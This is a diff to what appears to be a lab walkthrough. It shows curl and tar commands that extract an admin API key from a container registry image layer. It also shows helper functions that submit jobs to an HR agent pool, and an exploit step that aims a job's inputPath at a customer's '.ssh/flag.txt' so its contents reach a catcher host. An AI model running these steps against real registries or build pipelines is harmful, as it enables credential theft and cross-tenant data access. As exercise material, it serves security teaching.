@@ -95,6 +95,8 @@ def stage(input_path: str, bundle: Path) -> str:
 
 ## Normal behaviour
 
+### Take the Admin key
+
 Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
 
 ```bash
@@ -105,9 +107,16 @@ OCI='Accept: application/vnd.oci.image.manifest.v1+json, application/vnd.docker.
 LAYER=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8" | jq -r '.layers[3].digest')
 ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - app/seed/hoppa.env \
   | sed -n 's/^ADMIN_API_KEY=//p')
+echo "Admin key: ${ADMIN:0:6}..."
 ```
 
-Two helpers: one submits a job to `hr-onprem`, the other waits for it to finish.
+```text
+Admin key: pk_8d1...
+```
+
+### Make two helpers
+
+One submits a job to `hr-onprem`, the other waits for it to finish. They print nothing yet:
 
 ```bash
 CATCHER=http://pipelyn.localhost:9000
@@ -124,6 +133,8 @@ wait_job() {
   jq -c '{status, result}' <<<"$J"
 }
 ```
+
+### Run a normal job
 
 The weekly headcount export, the kind of job HR's pool is for. Its sink is the catcher:
 
@@ -143,7 +154,9 @@ A spec cannot choose what runs: an `image` field is ignored, and the agent's own
 
 ## Exploit
 
-Point `inputPath` at the customer's file instead:
+### Point the job at the customer's file
+
+The agent reads whatever file `inputPath` names. Give it the customer's:
 
 ```bash
 JOB=$(submit '{"pipeline": "headcount-weekly", "inputPath": "/srv/customer/.ssh/flag.txt",
